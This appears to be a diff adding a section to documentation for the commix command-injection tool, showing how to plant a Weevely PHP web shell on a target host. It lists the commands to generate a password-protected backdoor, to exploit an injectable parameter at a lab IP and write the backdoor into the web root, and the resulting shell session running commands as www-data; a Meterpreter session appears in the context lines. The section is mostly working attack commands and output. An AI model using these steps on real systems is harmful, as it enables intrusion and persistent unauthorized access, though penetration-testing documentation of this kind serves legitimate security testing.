@@ -36,3 +36,40 @@ OS          : Linux debian 3.16.0-4-586 #1 Debian 3.16.7-ckt9-3~deb8u1 (2015-04-
 Meterpreter : php/php
 meterpreter > 
 ```
+
+***
+
+####2. Upload a Weevely PHP web shell on target host.
+
+**Step 1 : Create the PHP web shell.**
+
+```
+weevely generate commix
+[generate.php] Backdoor file 'weevely.php' created with password 'commix'
+```
+
+**Step 2 : Use commix to create "weevely.php" file on target's "var/www/html/cmd/" directory.**
+
+`python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/weevely.php" --file-dest="/var/www/html/cmd/"`
+
+**Step 3 : Enjoy your shell!**
+
+```
+weevely http://192.168.178.4/cmd/weevely.php commix
+      ________                     __
+     |  |  |  |----.----.-.--.----'  |--.--.
+     |  |  |  | -__| -__| |  | -__|  |  |  |
+     |________|____|____|___/|____|__|___  | v1.1
+                                     |_____|
+              Stealth tiny web shell
+
+[+] Browse filesystem, execute commands or list available modules with ':help'
+[+] Current session: 'sessions/192.168.178.4/weevely.session'
+
+www-data@debian:/var/www/html/cmd $ ls -la
+total 16
+drwxrwxrwx 2 root     root     4096 May 18 02:02 .
+drwxrwxrwx 8 root     root     4096 May 14 01:49 ..
+-rw-rw-rw- 1 root     root      353 May  8 03:28 normal.php
+-rw-r--r-- 1 www-data www-data  606 May 18 02:02 weevely.php
+```
